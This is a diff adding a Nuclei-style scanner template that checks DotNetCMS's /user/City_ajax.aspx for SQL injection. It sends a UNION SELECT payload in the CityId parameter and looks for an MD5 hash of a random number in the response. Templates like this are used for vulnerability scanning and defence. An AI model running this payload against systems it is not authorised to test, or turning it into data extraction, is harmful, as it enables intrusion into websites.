@@ -1,0 +1,32 @@
+id: dotnetcms-sqli
+info:
+    name: dotnetcms-sqli
+    author: xlens
+    severity: high
+    reference:
+        - https://www.cnblogs.com/rebeyond/p/4951418.html
+        - http://wy.zone.ci/bug_detail.php?wybug_id=wooyun-2015-0150742
+    tags: xlens-seed,dotnetcms-sqli
+variables:
+    r1: '{{rand_int(800000000,1000000000)}}'
+    r2: '{{rand_int(1,100)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/user/City_ajax.aspx'
+      matchers-condition: and
+      matchers:
+        - type: status
+          status:
+            - 200
+    - id: r1
+      method: GET
+      path:
+        - '{{BaseURL}}/user/City_ajax.aspx?CityId={{r2}}''union%20select%20sys.fn_sqlvarbasetostr(HashBytes(''MD5'',''{{r1}}'')),2--'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - status_code == 200 && contains(body, to_string(md5(to_string(r1))))
+flow: http(0) && http(1)
